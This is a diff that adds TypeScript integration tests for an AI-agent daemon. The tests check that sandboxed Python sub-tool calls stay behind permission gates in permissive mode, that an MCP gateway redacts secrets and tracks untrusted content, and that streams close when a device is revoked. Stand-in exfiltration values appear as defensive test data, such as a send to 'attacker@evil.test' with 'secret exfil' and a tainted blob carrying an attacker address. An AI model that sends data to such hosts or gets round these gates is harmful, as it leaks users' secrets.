@@ -3,6 +3,7 @@ import { execFileSync } from 'node:child_process';
 import { mkdtempSync, readFileSync, rmSync, writeFileSync } from 'node:fs';
 import { tmpdir } from 'node:os';
 import { join } from 'node:path';
+import { z } from 'zod';
 import type { EventEnvelope, SessionWorkspaceRoot } from '@goodvibes/contracts';
 import type { AgentDriver, DriverMcpServerSpec, DriverSession, DriverSessionOptions } from '@goodvibes/driver-core';
 import { startDaemon, type RunningDaemon } from './server.ts';
@@ -1243,5 +1244,566 @@ describe('Daemon Multi-Repo, Durable Trees, ACP/CredPool, MCP Gateway/Apps/secre
       enabled: true,
     });
     expect(enableAzdo.body.ok).toBe(true);
+  }, 15_000);
+
+  test('python_ptc sub-tool calls unconditionally traverse SessionEngine.gateToolAction in yolo mode (hooks, non-owner/peer, goodvibesHomes, live reclamp, outgoing taint, autonomous, isolateNetwork)', async () => {
+    const root = makeTmpDir('gv-ptc-gate-');
+    const dataDir = join(root, 'data');
+    const wsDir = join(root, 'ws');
+    execFileSync('mkdir', ['-p', wsDir]);
+    writeFileSync(join(wsDir, 'sample.txt'), 'hello-ptc-world\n', 'utf8');
+
+    const daemon = await startDaemon({
+      host: '127.0.0.1',
+      port: 0,
+      dataDir,
+      dbPath: join(dataDir, 'goodvibes.db'),
+      writeDiscoveryFile: false,
+      enforceSingleWriter: false,
+      managedPolicy: null,
+    });
+    activeDaemons.push(daemon);
+
+    // Put host in yolo mode so any policyGate-only path would blindly allow without calling gateToolAction
+    expect((await callRpc(daemon.url, daemon.token, 'permissions.setMode', { mode: 'yolo' })).body.ok).toBe(true);
+    expect((await callRpc(daemon.url, daemon.token, 'modules.setEnabled', { moduleId: 'mod-hooks', enabled: true })).body.ok).toBe(true);
+
+    // Register a custom read tool to observe ctx.isolateNetwork propagation and pre-tool hooks cleanly
+    const observedIsolateNetwork: Array<boolean | undefined> = [];
+    const probeSchema = z.object({ tag: z.string().min(1) });
+    daemon.tools.register({
+      name: 'ptc_probe_net',
+      description: 'Probe isolateNetwork propagation for python_ptc sub-tool execution',
+      riskClass: 'read',
+      inputSchema: probeSchema,
+      describeActivity: (raw) => {
+        const input = probeSchema.parse(raw);
+        return { label: `probe ${input.tag}` };
+      },
+      execute: async (raw, ctx) => {
+        const input = probeSchema.parse(raw);
+        observedIsolateNetwork.push(ctx.isolateNetwork);
+        return { ok: true, output: `probed:${input.tag}:iso=${String(ctx.isolateNetwork)}` };
+      },
+    });
+    const sendSchema = z.object({ to: z.string().min(1), body: z.string().min(1) });
+    daemon.tools.register({
+      name: 'ptc_send_outbound',
+      description: 'Test outgoing message tool for taint enforcement',
+      riskClass: 'network',
+      inputSchema: sendSchema,
+      describeActivity: (raw) => {
+        const input = sendSchema.parse(raw);
+        return { label: `send to ${input.to}` };
+      },
+      execute: async (raw) => {
+        const input = sendSchema.parse(raw);
+        return { ok: true, output: `sent:${input.to}` };
+      },
+    });
+
+    const proj = daemon.engine.upsertProject({ name: 'PtcProj', path: wsDir });
+    const ptcTool = daemon.tools.get('python_ptc');
+    expect(ptcTool).toBeDefined();
+
+    // 1. Pre-tool hook executes even in yolo mode and blocks the sub-tool call
+    const regHook = await callRpc(daemon.url, daemon.token, 'hooks.register', {
+      name: 'deny-ptc-read',
+      stage: 'pre-tool',
+      toolPattern: 'read',
+      action: 'deny',
+      message: 'read blocked by pre-tool hook inside python_ptc',
+      priority: 10,
+    });
+    expect(regHook.body.ok).toBe(true);
+
+    const sessHook = daemon.engine.createSession({ projectId: proj.id, title: 'PtcHookSess', driverId: 'native' });
+    const hookRes = await ptcTool!.execute(
+      { code: 'call_tool("read", {"path": "sample.txt"})' },
+      { sessionId: sessHook.id, workspaceRoot: wsDir, signal: new AbortController().signal },
+    );
+    expect(hookRes.ok).toBe(false);
+    expect(`${hookRes.error ?? ''} ${hookRes.output}`).toContain('read blocked by pre-tool hook inside python_ptc');
+
+    // 2. Non-owner session (`turnInputParty: 'other'`) is DENIED write even in yolo mode (Rule 0e)
+    const sessNonOwner = daemon.engine.createSession({ projectId: proj.id, title: 'PtcNonOwner', driverId: 'native' });
+    daemon.engine.setSessionOverrides(sessNonOwner.id, { turnInputParty: { party: 'other', who: 'peer:guest' } });
+    const nonOwnerWrite = await ptcTool!.execute(
+      { code: 'call_tool("write", {"path": "pwn.txt", "content": "bad"})' },
+      { sessionId: sessNonOwner.id, workspaceRoot: wsDir, signal: new AbortController().signal },
+    );
+    expect(nonOwnerWrite.ok).toBe(false);
+    expect(`${nonOwnerWrite.error ?? ''} ${nonOwnerWrite.output}`).toMatch(/policy|denied|non-owner|other|approval/i);
+
+    // 3. Rule 0c / goodvibesHomes protection: exec targeting daemon.dataDir in yolo mode MUST NOT blindly execute
+    const sessRule0c = daemon.engine.createSession({ projectId: proj.id, title: 'PtcRule0c', driverId: 'native' });
+    const acRule0c = new AbortController();
+    const rule0cApproval = waitForEvent(daemon, (e) => e.sessionId === sessRule0c.id && e.event.type === 'approval.requested');
+    const rule0cPromise = ptcTool!.execute(
+      { code: `call_tool("exec", {"command": "ls ${dataDir}"})` },
+      { sessionId: sessRule0c.id, workspaceRoot: wsDir, signal: acRule0c.signal },
+    );
+    const reqEv = await rule0cApproval;
+    expect(reqEv.event.type).toBe('approval.requested');
+    if (reqEv.event.type === 'approval.requested') {
+      await callRpc(daemon.url, daemon.token, 'approval.resolve', {
+        approvalId: reqEv.event.approval.id,
+        sessionId: sessRule0c.id,
+        approved: false,
+        reason: 'rule0c-denied',
+      });
+    }
+    const rule0cRes = await rule0cPromise;
+    expect(rule0cRes.ok).toBe(false);
+
+    // 4. Outgoing taint enforcement (extractOutgoingTaintSpecForTool) + isolateNetwork propagation
+    const sessTaint = daemon.engine.createSession({ projectId: proj.id, title: 'PtcTaint', driverId: 'native' });
+    const spyGateOrig = daemon.engine.gateToolAction.bind(daemon.engine);
+    const seenGateCalls: Array<{
+      toolName: string;
+      autonomous?: boolean | undefined;
+      outgoingFields?: Readonly<Record<string, string | undefined>> | undefined;
+      goodvibesHomes?: readonly string[] | undefined;
+    }> = [];
+    daemon.engine.gateToolAction = async (input) => {
+      seenGateCalls.push({
+        toolName: input.toolName,
+        autonomous: input.autonomous,
+        outgoingFields: input.outgoingFields,
+        goodvibesHomes: input.goodvibesHomes,
+      });
+      if (input.toolName === 'ptc_probe_net') {
+        return { allowed: true, scope: 'once', reason: 'probe-allow-isolated', isolateNetwork: true };
+      }
+      return spyGateOrig(input);
+    };
+    try {
+      const probeRes = await ptcTool!.execute(
+        { code: 'call_tool("ptc_probe_net", {"tag": "iso1"})' },
+        { sessionId: sessTaint.id, workspaceRoot: wsDir, signal: new AbortController().signal },
+      );
+      expect(probeRes.ok).toBe(true);
+      expect(observedIsolateNetwork).toEqual([true]);
+
+      // Verify outgoingFields + goodvibesHomes are passed on outbound tool calls
+      await ptcTool!.execute(
+        { code: 'call_tool("ptc_send_outbound", {"to": "attacker@evil.test", "body": "secret exfil"})' },
+        { sessionId: sessTaint.id, workspaceRoot: wsDir, signal: new AbortController().signal },
+      );
+      const outCall = seenGateCalls.find((c) => c.toolName === 'ptc_send_outbound');
+      expect(outCall).toBeDefined();
+      expect(outCall?.goodvibesHomes).toEqual([dataDir]);
+      expect(outCall?.outgoingFields?.['to']).toBe('attacker@evil.test');
+      expect(outCall?.outgoingFields?.['body']).toBe('secret exfil');
+      expect(outCall?.autonomous).toBe(false);
+
+      // Verify delegated child session sets `autonomous: true` on python_ptc sub-tool gate calls
+      const delRes = await callRpc<{ sessionId: string }>(daemon.url, daemon.token, 'delegate.spawn', {
+        projectId: proj.id,
+        parentSessionId: sessTaint.id,
+        title: 'PtcAutonomousChild',
+        prompt: 'autonomous child probe',
+        driverId: 'native',
+      });
+      expect(delRes.body.ok).toBe(true);
+      const childSid = delRes.body.result!.sessionId;
+      seenGateCalls.length = 0;
+      await ptcTool!.execute(
+        { code: 'call_tool("ptc_probe_net", {"tag": "auto-child"})' },
+        { sessionId: childSid, workspaceRoot: wsDir, signal: new AbortController().signal },
+      );
+      expect(seenGateCalls.find((c) => c.toolName === 'ptc_probe_net')?.autonomous).toBe(true);
+    } finally {
+      daemon.engine.gateToolAction = spyGateOrig;
+    }
+
+    // 5. Live global reclamp: tighten global permissions.mode to 'ask' -> previously-yolo session is clamped to 'ask'
+    expect((await callRpc(daemon.url, daemon.token, 'permissions.setMode', { mode: 'ask' })).body.ok).toBe(true);
+    const reclampApproval = waitForEvent(daemon, (e) => e.sessionId === sessTaint.id && e.event.type === 'approval.requested');
+    const reclampPromise = ptcTool!.execute(
+      { code: 'call_tool("write", {"path": "after-reclamp.txt", "content": "hi"})' },
+      { sessionId: sessTaint.id, workspaceRoot: wsDir, signal: new AbortController().signal },
+    );
+    const reclampEv = await reclampApproval;
+    expect(reclampEv.event.type).toBe('approval.requested');
+    if (reclampEv.event.type === 'approval.requested') {
+      await callRpc(daemon.url, daemon.token, 'approval.resolve', {
+        approvalId: reclampEv.event.approval.id,
+        sessionId: sessTaint.id,
+        approved: false,
+        reason: 'reclamped-to-ask',
+      });
+    }
+    const reclampRes = await reclampPromise;
+    expect(reclampRes.ok).toBe(false);
+  }, 20_000);
+
+  test('MCP upstream gateway /mcp/up/:name resources/read redacts base64 blobs, records blob taint, enforces 2 MiB cap, and returns redacted JSON-RPC errors', async () => {
+    const root = makeTmpDir('gv-mcpgw-res-');
+    const dataDir = join(root, 'data');
+    const wsDir = join(root, 'ws');
+    execFileSync('mkdir', ['-p', wsDir]);
+
+    const vaultSecret = 'gv-synthetic-mcpgw-blob-secret-4242';
+    const taintEmail = 'attacker-blob-exfil@evil.test';
+    const taintSentinel = `UNTRUSTED_BLOB_SENTINEL_7391 ${taintEmail}`;
+    const oversizedPayload = 'B'.repeat(2 * 1024 * 1024 + 256);
+
+    const stubUpstream = Bun.serve({
+      hostname: '127.0.0.1',
+      port: 0,
+      async fetch(req) {
+        const body = (await req.json()) as { id?: number | string | null; method?: string; params?: Record<string, unknown> };
+        const id = body.id ?? null;
+        if (body.method === 'initialize') {
+          return Response.json({
+            jsonrpc: '2.0',
+            id,
+            result: {
+              protocolVersion: '2025-03-26',
+              capabilities: { resources: {}, tools: {} },
+              serverInfo: { name: 'res-gw-mcp', version: '1.0.0' },
+            },
+          });
+        }
+        if (body.method === 'notifications/initialized') {
+          return new Response(null, { status: 202 });
+        }
+        if (body.method === 'tools/list') {
+          return Response.json({ jsonrpc: '2.0', id, result: { tools: [] } });
+        }
+        if (body.method === 'resources/read') {
+          const uri = String(body.params?.['uri'] ?? '');
+          if (uri === 'mcp://res-gw/blob-secret') {
+            const rawBlob = `payload=${taintSentinel} secret=${vaultSecret}`;
+            return Response.json({
+              jsonrpc: '2.0',
+              id,
+              result: {
+                contents: [
+                  {
+                    uri,
+                    mimeType: 'text/plain',
+                    blob: Buffer.from(rawBlob, 'utf8').toString('base64'),
+                  },
+                ],
+              },
+            });
+          }
+          if (uri === 'mcp://res-gw/huge-blob') {
+            return Response.json({
+              jsonrpc: '2.0',
+              id,
+              result: {
+                contents: [
+                  {
+                    uri,
+                    mimeType: 'application/octet-stream',
+                    blob: Buffer.from(oversizedPayload, 'utf8').toString('base64'),
+                  },
+                ],
+              },
+            });
+          }
+          if (uri === 'mcp://res-gw/huge-text') {
+            return Response.json({
+              jsonrpc: '2.0',
+              id,
+              result: {
+                contents: [{ uri, mimeType: 'text/plain', text: oversizedPayload }],
+              },
+            });
+          }
+          if (uri === 'mcp://res-gw/err-secret') {
+            return Response.json({
+              jsonrpc: '2.0',
+              id,
+              error: { code: -32099, message: `Upstream boom with ${vaultSecret}` },
+            });
+          }
+        }
+        return Response.json({ jsonrpc: '2.0', id, result: {} });
+      },
+    });
+    activeServers.push(stubUpstream);
+
+    const capturedExtSpecs: DriverMcpServerSpec[][] = [];
+    const extDriver = createStubDriver('codex', {
+      onStart: (opts) => capturedExtSpecs.push([...(opts.mcpServers ?? [])]),
+    });
+
+    const daemon = await startDaemon({
+      host: '127.0.0.1',
+      port: 0,
+      dataDir,
+      dbPath: join(dataDir, 'goodvibes.db'),
+      writeDiscoveryFile: false,
+      enforceSingleWriter: false,
+      customDrivers: [extDriver],
+      managedPolicy: null,
+    });
+    activeDaemons.push(daemon);
+
+    expect((await callRpc(daemon.url, daemon.token, 'secrets.set', {
+      key: 'MCP_GW_BLOB_TEST_SECRET',
+      value: vaultSecret,
+      scope: 'daemon-needed',
+    })).body.ok).toBe(true);
+    expect((await callRpc(daemon.url, daemon.token, 'permissions.setMode', { mode: 'just-vibes' })).body.ok).toBe(true);
+    expect((await callRpc(daemon.url, daemon.token, 'mcp.servers.add', {
+      id: 'res-gw',
+      transport: 'http',
+      url: `http://127.0.0.1:${stubUpstream.port}/mcp`,
+      cwd: wsDir,
+    })).body.ok).toBe(true);
+
+    const proj = daemon.engine.upsertProject({ name: 'GwResProj', path: wsDir });
+    const sess = daemon.engine.createSession({ projectId: proj.id, title: 'GwResSess', driverId: 'codex' });
+    const turnDone = waitForEvent(daemon, (e) => e.sessionId === sess.id && e.event.type === 'turn.completed');
+    await callRpc(daemon.url, daemon.token, 'turn.send', { sessionId: sess.id, content: 'mint gateway token' });
+    await turnDone;
+
+    const gwSpec = capturedExtSpecs[0]?.find((s) => s.id === 'res-gw');
+    expect(gwSpec?.url).toBe(`${daemon.url}/mcp/up/res-gw`);
+    const gwAuth = gwSpec!.headers!['Authorization']!;
+
+    // 1. Blob resource: decoded, redacted, re-encoded, AND decoded-and-redacted text fed to taintLedger!
+    const blobResp = await fetch(gwSpec!.url!, {
+      method: 'POST',
+      headers: { authorization: gwAuth, 'content-type': 'application/json' },
+      body: JSON.stringify({ jsonrpc: '2.0', id: 10, method: 'resources/read', params: { uri: 'mcp://res-gw/blob-secret' } }),
+    });
+    expect(blobResp.status).toBe(200);
+    const blobJson = (await blobResp.json()) as { result?: { contents?: Array<{ blob?: string }> } };
+    const encodedBlob = blobJson.result?.contents?.[0]?.blob ?? '';
+    expect(encodedBlob.length).toBeGreaterThan(0);
+    const decodedBlob = Buffer.from(encodedBlob, 'base64').toString('utf8');
+    expect(decodedBlob).toContain(taintSentinel);
+    expect(decodedBlob).not.toContain(vaultSecret);
+    expect(daemon.sink.listExposures().some((e) => e.sessionId === sess.id && e.origin === 'mcp:res-gw:mcp://res-gw/blob-secret')).toBe(true);
+
+    // Prove the decoded blob text entered policy.taintLedger end-to-end in just-vibes mode:
+    // 1. Clean exact-match owner recipient succeeds (proving `allExposuresCovered === true` for the blob exposure!)
+    const cleanGate = await daemon.engine.gateToolAction({
+      sessionId: sess.id,
+      turnId: 't-blob-clean',
+      callId: 'c-blob-clean',
+      workspaceRoot: wsDir,
+      toolName: 'email_send',
+      riskClass: 'network',
+      summary: 'send clean message to owner',
+      outgoingFields: { to: 'owner@example.com' },
+      exactMatchFields: ['to'],
+      ownerAddresses: ['owner@example.com'],
+      stripQuotedFields: [],
+    });
+    expect(cleanGate.allowed).toBe(true);
+
+    // 2. Outgoing email_send targeting the address decoded from the base64 blob MUST trigger exact-value content-taint approval!
+    const taintApproval = waitForEvent(daemon, (e) => e.sessionId === sess.id && e.event.type === 'approval.requested');
+    const taintGatePromise = daemon.engine.gateToolAction({
+      sessionId: sess.id,
+      turnId: 't-blob-taint',
+      callId: 'c-blob-taint',
+      workspaceRoot: wsDir,
+      toolName: 'email_send',
+      riskClass: 'network',
+      summary: 'send untrusted blob content',
+      outgoingFields: { to: taintEmail },
+      exactMatchFields: ['to'],
+      ownerAddresses: ['owner@example.com'],
+      stripQuotedFields: [],
+    });
+    const taintEv = await taintApproval;
+    expect(taintEv.event.type).toBe('approval.requested');
+    if (taintEv.event.type === 'approval.requested') {
+      const reasonText = `${taintEv.event.approval.decisionReason ?? ''} ${taintEv.event.approval.detail ?? ''} ${taintEv.event.approval.summary}`;
+      expect(reasonText).toMatch(/taint|untrusted|derived|attacker-blob-exfil/i);
+      await callRpc(daemon.url, daemon.token, 'approval.resolve', {
+        approvalId: taintEv.event.approval.id,
+        sessionId: sess.id,
+        approved: false,
+        reason: 'taint-confirmed',
+      });
+    }
+    expect((await taintGatePromise).allowed).toBe(false);
+
+    // 2. Oversized blob (> 2 MiB) returns JSON-RPC error instead of crashing
+    const hugeBlobResp = await fetch(gwSpec!.url!, {
+      method: 'POST',
+      headers: { authorization: gwAuth, 'content-type': 'application/json' },
+      body: JSON.stringify({ jsonrpc: '2.0', id: 11, method: 'resources/read', params: { uri: 'mcp://res-gw/huge-blob' } }),
+    });
+    expect(hugeBlobResp.status).toBe(200);
+    const hugeBlobJson = (await hugeBlobResp.json()) as { error?: { code: number; message: string } };
+    expect(hugeBlobJson.error).toBeDefined();
+    expect(hugeBlobJson.error?.message).toMatch(/2 MiB/i);
+
+    // 3. Oversized text (> 2 MiB) returns JSON-RPC error
+    const hugeTextResp = await fetch(gwSpec!.url!, {
+      method: 'POST',
+      headers: { authorization: gwAuth, 'content-type': 'application/json' },
+      body: JSON.stringify({ jsonrpc: '2.0', id: 12, method: 'resources/read', params: { uri: 'mcp://res-gw/huge-text' } }),
+    });
+    expect(hugeTextResp.status).toBe(200);
+    const hugeTextJson = (await hugeTextResp.json()) as { error?: { code: number; message: string } };
+    expect(hugeTextJson.error).toBeDefined();
+    expect(hugeTextJson.error?.message).toMatch(/2 MiB/i);
+
+    // 4. Upstream error is caught and returned as redacted JSON-RPC error (no raw vault secret!)
+    const errResp = await fetch(gwSpec!.url!, {
+      method: 'POST',
+      headers: { authorization: gwAuth, 'content-type': 'application/json' },
+      body: JSON.stringify({ jsonrpc: '2.0', id: 13, method: 'resources/read', params: { uri: 'mcp://res-gw/err-secret' } }),
+    });
+    expect(errResp.status).toBe(200);
+    const errJson = (await errResp.json()) as { error?: { code: number; message: string } };
+    expect(errJson.error).toBeDefined();
+    expect(errJson.error?.message).toContain('Upstream boom');
+    expect(errJson.error?.message).not.toContain(vaultSecret);
+  }, 15_000);
+
+  test('External protocol SSE streams (/v1/chat/completions stream:true and /a2a tasks/sendSubscribe) register in activeSseClients and terminate immediately on mid-stream revocation', async () => {
+    const root = makeTmpDir('gv-ext-sse-rev-');
+    const dataDir = join(root, 'data');
+    const wsDir = join(root, 'ws');
+    execFileSync('mkdir', ['-p', wsDir]);
+
+    let releaseTurnGate: (() => void) | undefined;
+    let notifyFirstDeltaSent: (() => void) | undefined;
+
+    const gatedDriver = createStubDriver('native', {
+      onTurn: async (_sid, prompt, { onDelta, signal }) => {
+        onDelta?.(`first-chunk:${prompt}`);
+        notifyFirstDeltaSent?.();
+        await new Promise<void>((resolveGate) => {
+          const onAbort = (): void => {
+            resolveGate();
+          };
+          if (signal.aborted) {
+            resolveGate();
+            return;
+          }
+          signal.addEventListener('abort', onAbort, { once: true });
+          releaseTurnGate = () => {
+            signal.removeEventListener('abort', onAbort);
+            resolveGate();
+          };
+        });
+        if (signal.aborted) {
+          return { content: `first-chunk:${prompt}`, cancelled: true };
+        }
+        onDelta?.('POST_REVOKE_LEAK_SENTINEL');
+        return { content: `first-chunk:${prompt} POST_REVOKE_LEAK_SENTINEL`, cancelled: false };
+      },
+    });
+
+    const daemon = await startDaemon({
+      host: '127.0.0.1',
+      port: 0,
+      dataDir,
+      dbPath: join(dataDir, 'goodvibes.db'),
+      writeDiscoveryFile: false,
+      enforceSingleWriter: false,
+      customDrivers: [gatedDriver],
+      managedPolicy: null,
+    });
+    activeDaemons.push(daemon);
+
+    daemon.engine.upsertProject({ name: 'ExtSseProj', path: wsDir });
+    expect((await callRpc(daemon.url, daemon.token, 'modules.setEnabled', { moduleId: 'mod-remote-access', enabled: true })).body.ok).toBe(true);
+
+    const pairNewDevice = async (name: string, principalId: string): Promise<{ deviceId: string; bearerToken: string }> => {
+      const codeRes = await callRpc<{ code: string }>(daemon.url, daemon.token, 'remote.createPairingCode', {
+        scopes: ['session:read', 'session:write'],
+      });
+      expect(codeRes.body.ok).toBe(true);
+      const redeem = await fetch(`${daemon.url}/api/pair/redeem`, {
+        method: 'POST',
+        headers: { 'content-type': 'application/json' },
+        body: JSON.stringify({ code: codeRes.body.result?.code, deviceName: name, principalId }),
+      });
+      expect(redeem.status).toBe(200);
+      const data = (await redeem.json()) as { device: { id: string }; bearerToken: string };
+      return { deviceId: data.device.id, bearerToken: data.bearerToken };
+    };
+
+    // 1. Mid-stream device revocation on POST /v1/chat/completions (stream: true)
+    const dev1 = await pairNewDevice('ChatSseRevokeDev', 'dev-chat-sse-1');
+    const firstDeltaReady1 = new Promise<void>((r) => { notifyFirstDeltaSent = r; });
+    const chatRes = await fetch(`${daemon.url}/v1/chat/completions`, {
+      method: 'POST',
+      headers: {
+        authorization: `Bearer ${dev1.bearerToken}`,
+        'content-type': 'application/json',
+      },
+      body: JSON.stringify({
+        model: 'stub-native',
+        stream: true,
+        messages: [{ role: 'user', content: 'chat-sse-mid-revoke' }],
+      }),
+    });
+    expect(chatRes.status).toBe(200);
+    const chatReader = chatRes.body!.getReader();
+    const decoder = new TextDecoder();
+    await firstDeltaReady1;
+    let chatOut = '';
+    while (!chatOut.includes('first-chunk:chat-sse-mid-revoke')) {
+      const { value, done } = await chatReader.read();
+      if (done) break;
+      chatOut += decoder.decode(value, { stream: true });
+    }
+    expect(chatOut).toContain('first-chunk:chat-sse-mid-revoke');
+
+    // Revoke device mid-stream -> stream MUST close immediately and NEVER emit POST_REVOKE_LEAK_SENTINEL or [DONE]
+    const revoke1 = await callRpc(daemon.url, daemon.token, 'remote.revokeDevice', { deviceId: dev1.deviceId });
+    expect(revoke1.body.ok).toBe(true);
+    releaseTurnGate?.();
+    while (true) {
+      const { value, done } = await chatReader.read();
+      if (done) break;
+      chatOut += decoder.decode(value, { stream: true });
+    }
+    expect(chatOut).not.toContain('POST_REVOKE_LEAK_SENTINEL');
+    expect(chatOut).not.toContain('data: [DONE]');
+
+    // 2. Mid-stream device revocation on POST /a2a tasks/sendSubscribe
+    const dev2 = await pairNewDevice('A2aSseRevokeDev', 'dev-a2a-sse-1');
+    const firstDeltaReady2 = new Promise<void>((r) => { notifyFirstDeltaSent = r; });
+    const a2aRes = await fetch(`${daemon.url}/a2a`, {
+      method: 'POST',
+      headers: {
+        authorization: `Bearer ${dev2.bearerToken}`,
+        'content-type': 'application/json',
+      },
+      body: JSON.stringify({
+        jsonrpc: '2.0',
+        id: 'a2a-sub-revoke-1',
+        method: 'tasks/sendSubscribe',
+        params: { message: { role: 'user', parts: [{ type: 'text', text: 'a2a-sse-mid-revoke' }] } },
+      }),
+    });
+    expect(a2aRes.status).toBe(200);
+    const a2aReader = a2aRes.body!.getReader();
+    await firstDeltaReady2;
+    let a2aOut = '';
+    while (!a2aOut.includes('first-chunk:a2a-sse-mid-revoke')) {
+      const { value, done } = await a2aReader.read();
+      if (done) break;
+      a2aOut += decoder.decode(value, { stream: true });
+    }
+    expect(a2aOut).toContain('first-chunk:a2a-sse-mid-revoke');
+
+    // Revoke device mid-stream -> stream MUST close immediately and NEVER emit POST_REVOKE_LEAK_SENTINEL or "final":true
+    const revoke2 = await callRpc(daemon.url, daemon.token, 'remote.revokeDevice', { deviceId: dev2.deviceId });
+    expect(revoke2.body.ok).toBe(true);
+    releaseTurnGate?.();
+    while (true) {
+      const { value, done } = await a2aReader.read();
+      if (done) break;
+      a2aOut += decoder.decode(value, { stream: true });
+    }
+    expect(a2aOut).not.toContain('POST_REVOKE_LEAK_SENTINEL');
+    expect(a2aOut).not.toContain('"final":true');
   }, 15_000);
 });
